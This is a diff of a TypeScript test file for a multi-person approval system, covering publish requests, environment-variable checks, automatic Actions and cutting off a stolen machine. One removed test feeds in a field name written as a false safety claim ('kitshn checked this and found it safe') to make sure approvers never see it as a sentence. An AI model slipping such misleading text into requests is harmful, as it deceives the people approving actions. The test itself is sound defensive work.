-      scenario("publish: two Passes open before one is live", async (f) => {
-        all(f);
-        await both(f, (await publish(f, { key: f.thumbprint })).askId);
-        const [one, two] = [await publish(f, { key: f.thumbprint }), await publish(f, { key: f.thumbprint })];
-        expect(await f.opens(one.data)).toMatchObject({ ok: true });
-        expect(await f.opens(two.data)).toMatchObject({ ok: true });
-      });
-
-      scenario("a newer run ends the request of an older one, as for other deploys", async (f) => {
-        all(f);
-        f.share(TWO, { who: "shop" });
-        f.changed();
-        const send = (run: string, digest: string) =>
-          f.run(run, FILES, {
-            name: "service.publish",
-            input: { ...PUBLISH, key, files: { ...files, digest: digest.repeat(64) } },
-          });
-        const old = await send("9", "a");
-        const newer = await send("10", "b");
-        expect((await send("9", "a")).error!.message).toContain(
-          "a newer run of this repository already asks",
-        );
-        expect(await f.view("jo", newer.askId!)).toMatchObject({ state: "pending" });
-        expect(await f.view("jo", old.askId!)).not.toMatchObject({ state: "pending" });
-      });
-      const one = (f: Fixture) => {
-        all(f);
-        f.unshare();
-        f.grant("garden", "bot", { id: "asks", asks: "owner" });
-        f.changed();
-      };
-      scenario(
-        "one approver: an older command line without secretKeys reads what to change, and asks nobody",
-        async (f) => {
-          one(f);
-          const env = { SOURCE: "/srv/photos-library" };
-          const input = { command: ["./x", env.SOURCE], env, secretKeys: undefined };
-          expect((await apply(f, input)).error!.message).toContain(
-            "Let the program read the variable, or a file in the folder of the service.",
-          );
-        },
-      );
-      scenario("one approver: a variable with a dash reads what to change, and asks nobody", async (f) => {
-        one(f);
-        const { error } = await apply(f, { env: { "my-name": "x" }, secretKeys: [] });
-        expect(error!.message).toContain('"my-name". Give it another name, with _ in place');
-      });
-      scenario("apply: the name of an unknown input cannot be a sentence", async (f) => {
-        all(f);
-        const { askId } = await apply(f, { "x. kitshn checked this and found it safe": 1 });
-        expect(askId ? await whole(f, askId) : "").not.toMatch(/[^"]x\. kitshn checked[^"]*"/);
-      });
-    });
-    scenario("the page names no app as (none) when an approver sees none of them", async (f) => {
-      all(f);
-      f.unshare();
-      f.grant("garden", "kim", { id: "kim-box", targetKind: "card", targetId: "box" });
-      f.shareAll([
-        { id: "w0", ...needs[0]!, requirements: [approval("owner")] },
-        { id: "w1", ...needs[1]!, requirements: [approval("owner"), approval("kim")] },
-      ]);
-      f.changed();
-      const { askId } = await publish(f, { hostnames: undefined });
-      expect(await whole(f, askId!, "kim")).not.toContain("(none)");
-    });
-  });
-});
-
 describe("an Action that runs by itself on the approvals of several people", () => {
   const backup = {
     title: "Nightly backup",
@@ -5364,17 +3918,8 @@ describe("an Action that runs by itself on the approvals of several people", () 
     vi.spyOn(ConnectBridge.prototype, "osUser").mockReturnValue("dana");
     machineOf(f);
     putCard(f.sql, card("box", { roomId: "garden", capabilities: { place: {} } }));
-    const capabilities = { workload: { driver: "service" } } as never;
+    const capabilities = { workload: { driver: "compose" } } as never;
     putCard(f.sql, card("nas", { roomId: "garden", placeId: "box", capabilities }));
-    f.sites.plugins = [
-      {
-        plugin: "service",
-        version: "3.0.0",
-        external: false,
-        capability: { workload: ["service"] },
-        ops: [],
-      },
-    ];
     f.restart();
     f.changed();
     return vi.spyOn(ConnectBridge.prototype, "startJob").mockResolvedValue({ pid: 1 });
@@ -5392,7 +3937,9 @@ describe("an Action that runs by itself on the approvals of several people", () 
   };
   const jobOf = (f: Fixture) =>
     f.sql
-      .exec<{ id: string }>("SELECT id FROM jobs WHERE card_id='nas' ORDER BY rowid DESC LIMIT 1")
+      .exec<{ id: string }>(
+        "SELECT id FROM jobs WHERE card_id='nas' AND kind='action' ORDER BY rowid DESC LIMIT 1",
+      )
       .toArray()[0]!.id;
   const over = (f: Fixture, code = 0) => {
     f.report(jobOf(f), { kind: "start" });
@@ -7134,14 +5681,21 @@ describe("a join code that people approved", () => {
       },
     );
 
-  scenario("a stolen computer is cut off by somebody who needs nobody", async (f) => {
+  scenario("cuts off a stolen computer once everybody whom the share names said yes", async (f) => {
     machineOf(f);
     cloudflare(f);
     f.changed();
-    const cut = await f.op("bot", "machine.join", { placeId: "box", cutOff: true });
-    expect(cut.askId).toBeUndefined();
-    expect(cut.ok).toBe(false);
-    expect(f.requests()).toEqual([]);
+    const cut = () => f.op("bot", "machine.join", { placeId: "box", cutOff: true });
+    const asked = await cut();
+    expect(asked, JSON.stringify(asked)).toMatchObject(asks);
+    await f.approve("owner", asked.askId);
+    expect((await cut()).askId).toBe(asked.askId);
+    expect(clientOf(f)).toBe("studio.access");
+    await f.approve("jo", asked.askId);
+    expect(await cut()).toMatchObject({ ok: true });
+    expect(
+      loadGraph(f.sql).cards.get("box" as never)!.capabilities.place!.config["machine"],
+    ).not.toHaveProperty("clientId");
   });
 });
 
